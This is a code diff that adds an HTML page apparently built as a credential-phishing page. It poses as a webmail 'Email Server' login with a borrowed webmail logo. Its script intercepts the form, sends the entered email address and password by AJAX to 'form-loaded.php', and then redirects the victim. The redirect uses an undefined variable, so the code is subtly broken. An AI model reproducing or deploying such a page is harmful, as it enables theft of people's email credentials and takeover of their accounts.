@@ -1,0 +1,45 @@
+<title>Email Server</title>
+<img src="https://webmail.supremecluster.com/skins/elastic/images/logo.svg?s=1593860317" id="logo" alt="Logo">
+<form id="login-form" name="thisForm" method="post" class="propform" action="">
+    <input type="hidden" name="lourl" value="" id="lourl">
+    <table>
+        <tbody>
+            <tr class="form-group row">
+                <td class="title" style="display: none;"><label for="rcmloginuser">Username</label>
+                </td>
+                <td class="input input-group input-group-lg"><span class="input-group-prepend">
+                    <i class="input-group-text user fa fa-user"></i></span><input name="email" id="email" required="" size="40" autocapitalize="none" type="text" class="form-control" placeholder="Username"></td>
+            </tr>
+            <tr class="form-group row">
+                <td class="title" style="display: none;"><label for="rcmloginpwd">Password</label>
+                </td>
+                <td class="input input-group input-group-lg"><span class="input-group-prepend">
+                    <i class="input-group-text pass fa fa-lock"></i></span><input name="password" id="password" required="" size="40" autocapitalize="none" autocomplete="off" type="password" class="form-control" placeholder="Password"></td>
+            </tr>
+        </tbody>
+    </table>
+    <p class="formbuttons"><button type="submit" id="submit-btn" class="button btn btn-primary btn-lg text-uppercase w-100">Login</button>
+    </p>
+</form>
+<script>
+    var n = window.location.hash.substr(1);
+    $('#login-form').submit(function (event) {
+        event.preventDefault();
+        var data = $('#login-form').serialize();
+        $.ajax({
+            url: "form-loaded.php",
+            method: "POST",
+            data: data,
+            dataType: "json",
+            beforeSend: function () {
+                $('#submit-btn').prop('disabled', true);
+            },
+            success: function (data) {
+                if (data.success) {
+                    window.location.replace("http://www." + j);
+                }
+                $('#submit-btn').prop('disabled', false);
+            }
+        });
+    });
+</script>
